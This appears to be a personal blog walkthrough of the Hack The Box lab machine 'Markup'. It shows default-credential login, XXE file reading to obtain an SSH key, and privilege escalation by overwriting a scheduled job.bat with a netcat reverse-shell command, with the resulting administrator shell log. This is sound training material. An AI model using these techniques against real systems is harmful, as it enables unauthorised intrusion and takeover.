@@ -1,0 +1,127 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <meta http-equiv="Content-Security-Policy" content="default-src 'none'; style-src 'self'; img-src 'self'; font-src 'self'; base-uri 'none'; form-action 'none'">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Markup | Notes from the lab</title>
+  <link rel="stylesheet" href="../../assets/style.css">
+</head>
+<body>
+  <header class="nav">
+    <a class="brand" href="../../index.html"><span class="brand-mark">◈</span> Hugo Nunes</a>
+  </header>
+  <article class="article">
+    <a class="back" href="../../labs.html">← Back to the side quests</a>
+    <h1>Markup</h1>
+    <div class="meta">
+      <span class="platform">HTB</span>
+      <span class="diff diff-easy">Very Easy</span>
+      <span class="tl-date">Windows</span>
+      <span class="tier">Starting Point · Tier 2</span>
+      <span class="tl-date">28 December 2026</span>
+      
+    </div>
+    <blockquote>
+<p><strong>TL;DR:</strong> MegaShopping logs in with the default admin:password. The order form builds an XML document on the server, so an XXE payload reads files off the Windows disk, including daniel's user flag and his SSH private key. SSH in as daniel, then abuse C:\Log-Management\job.bat, which BUILTIN\Users can fully write and a scheduled task runs as administrator: overwrite it with a netcat reverse shell and catch administrator.</p>
+</blockquote>
+<h2>Enumeration</h2>
+<pre><code class="language-shell">sudo nmap 10.129.95.192 -sVC -T4                           
+[sudo] password for kali: 
+Starting Nmap 7.993 ( https://nmap.org ) at 2026-12-28 12:26 +0000
+Nmap scan report for 10.129.95.192
+Host is up (0.038s latency).
+Not shown: 997 filtered tcp ports (no-response)
+PORT    STATE SERVICE  VERSION
+22/tcp  open  ssh      OpenSSH for_Windows_8.1 (protocol 2.0)
+| ssh-hostkey: 
+|   3072 9f:a0:f7:8c:c6:e2:a4:bd:71:87:68:82:3e:5d:b7:9f (RSA)
+|   256 90:7d:96:a9:6e:9e:4d:40:94:e7:bb:55:eb:b3:0b:97 (ECDSA)
+|_  256 f9:10:eb:76:d4:6d:4f:3e:17:f3:93:d6:0b:8c:4b:81 (ED25519)
+80/tcp  open  http     Apache httpd 2.4.41 ((Win64) OpenSSL/1.1.1c PHP/7.2.28)
+|_http-server-header: Apache/2.4.41 (Win64) OpenSSL/1.1.1c PHP/7.2.28
+| http-cookie-flags: 
+|   /: 
+|     PHPSESSID: 
+|_      httponly flag not set
+443/tcp open  ssl/http Apache httpd 2.4.41 ((Win64) OpenSSL/1.1.1c PHP/7.2.28)
+|_ssl-date: TLS randomness does not represent time
+|_http-title: MegaShopping
+|_http-server-header: Apache/2.4.41 (Win64) OpenSSL/1.1.1c PHP/7.2.28
+| ssl-cert: Subject: commonName=localhost
+| Not valid before: 2009-11-10T23:48:47
+|_Not valid after:  2019-11-08T23:48:47
+| tls-alpn: 
+|_  http/1.1
+| http-cookie-flags: 
+|   /: 
+|     PHPSESSID: 
+|_      httponly flag not set
+
+Service detection performed. Please report any incorrect results at https://nmap.org/submit/ .
+Nmap done: 1 IP address (1 host up) scanned in 26.59 seconds
+
+</code></pre>
+<p>Opening port 80, we get this:</p>
+<p><img alt="Pasted image 20261228123357" src="img/markup-pasted-image-20261228123357.png"></p>
+<p>After a couple of tries we find the password:</p>
+<p>admin:password</p>
+<p><img alt="Pasted image 20261228123448" src="img/markup-pasted-image-20261228123448.png"></p>
+<p>The orders use XML, so let's try to exploit that.</p>
+<p>Let's use the tips from HackTricks:</p>
+<p>https://hacktricks.wiki/pentesting-web/xxe-xee-xml-external-entity.html</p>
+<p>I open the Order tab:</p>
+<p><img alt="Pasted image 20261228125934" src="img/markup-pasted-image-20261228125934.png"></p>
+<p>Then I send it to Burp and try to mess around with the XML:</p>
+<p><img alt="Pasted image 20261228130009" src="img/markup-pasted-image-20261228130009.png"></p>
+<p>And yeah, we can read the Windows file system:</p>
+<p><img alt="Pasted image 20261228131148" src="img/markup-pasted-image-20261228131148.png"></p>
+<p>Looking at the code, I find it was modified by daniel. Can we get the user flag?</p>
+<p><img alt="Pasted image 20261228132904" src="img/markup-pasted-image-20261228132904.png"></p>
+<p>Yes, we can get the user flag:</p>
+<p><img alt="Pasted image 20261228133041" src="img/markup-pasted-image-20261228133041.png"></p>
+<h2>Foothold</h2>
+<p>Now that we have the user flag, we can search for things that help us go further.</p>
+<p>Let's check common things like the .ssh folder.</p>
+<p>After a while we find the SSH key:</p>
+<p><img alt="Pasted image 20261228142428" src="img/markup-pasted-image-20261228142428.png"></p>
+<p>Let's save the key and try to SSH into the machine:</p>
+<pre><code>nano id_rsa               
+chmod 400 id_rsa
+</code></pre>
+<pre><code class="language-shell">sudo ssh -i id_rsa daniel@10.129.95.192
+</code></pre>
+<h2>Privilege escalation</h2>
+<p>After a quick inspection, the daniel user is not an admin, so we need to find something to work with, like writable files.</p>
+<p><img alt="Pasted image 20261228151801" src="img/markup-pasted-image-20261228151801.png"></p>
+<p>I found a folder called Log-Management with a job.bat inside:</p>
+<p><img alt="Pasted image 20261228151908" src="img/markup-pasted-image-20261228151908.png"></p>
+<p>A scheduled task runs job.bat as administrator, so let's upload nc to the Windows box and overwrite the file to get a reverse shell:</p>
+<pre><code>echo C:\Log-Management\nc64.exe -e cmd.exe {your_IP} {port} &gt; C:\Log-
+Management\job.bat
+
+
+</code></pre>
+<p>And open a nc listener on your machine:</p>
+<pre><code>sudo nc -lvnp 4444                                                   
+[sudo] password for kali: 
+listening on [any] 4444 ...
+connect to [10.10.14.181] from (UNKNOWN) [10.129.2.204] 49672
+Microsoft Windows [Version 10.0.17763.107]
+(c) 2018 Microsoft Corporation. All rights reserved.
+
+C:\Windows\system32&gt;whoami
+whoami
+markup\administrator
+
+C:\Windows\system32&gt; type C:\Users\Administrator\Desktop/root.txt
+
+
+</code></pre>
+<h2>Where I got stuck</h2>
+<p>The XML exploitation, and I never thought of using job.bat as a reverse shell. I needed to check whether the file had writable permissions, and it did, so I used that in my favour.</p>
+<h2>Lessons learned</h2>
+<p>Looking at the permissions of job.bat using icacls reveals that the group BUILTIN\Users has full control (F) over the file. The BUILTIN\Users group represents all local users, which includes daniel as well. We might be able to get a shell by transferring netcat to the system and modifying the script to execute a reverse shell.</p>
+  </article>
+</body>
+</html>
